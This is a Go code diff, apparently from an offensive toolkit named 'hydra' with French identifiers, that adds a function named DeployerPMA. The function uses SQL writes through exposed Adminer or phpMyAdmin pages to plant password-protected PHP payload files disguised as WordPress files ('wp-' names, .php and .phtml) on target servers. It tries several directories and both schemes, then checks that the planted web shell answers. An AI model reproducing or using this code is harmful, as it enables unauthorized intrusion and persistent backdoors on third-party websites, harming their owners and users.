@@ -12,6 +12,7 @@ import (
 
 	"hydra/internal/cpanel"
 	"hydra/internal/ftp"
+	"hydra/internal/pma"
 	"hydra/internal/sftp"
 	"hydra/internal/upload"
 )
@@ -236,6 +237,34 @@ func DeployerEndpoint(ctx context.Context, cible, chemin, typeVecteur string) (s
 		}
 	}
 	return "", fmt.Errorf("depot %s impossible: %w", typeVecteur, derniere)
+}
+
+// DeployerPMA depose la charge utile par une requete SQL sur un Adminer ouvert.
+func DeployerPMA(ctx context.Context, cible, cheminPage string) (string, error) {
+	if cheminPage == "" {
+		return "", fmt.Errorf("chemin de page absent")
+	}
+	motDePasse := MotDePasse()
+	var derniere error
+	for _, extension := range []string{".php", ".phtml"} {
+		nom := "wp-" + strings.ToLower(motDePasse[:6]) + extension
+		for _, dossier := range pma.Dossiers(cible) {
+			for _, schema := range []string{"https", "http"} {
+				page := schema + "://" + cible + cheminPage
+				if err := pma.Ecrire(ctx, page, dossier, nom, Charge(motDePasse)); err != nil {
+					derniere = err
+					continue
+				}
+				lien := schema + "://" + cible + "/" + nom + "?pass=" + url.QueryEscape(motDePasse)
+				if err := verifier(ctx, lien); err != nil {
+					derniere = err
+					continue
+				}
+				return lien, nil
+			}
+		}
+	}
+	return "", fmt.Errorf("depot SQL impossible: %w", derniere)
 }
 
 // SupprimerEndpoint retire un depot fait par un gestionnaire de fichiers.
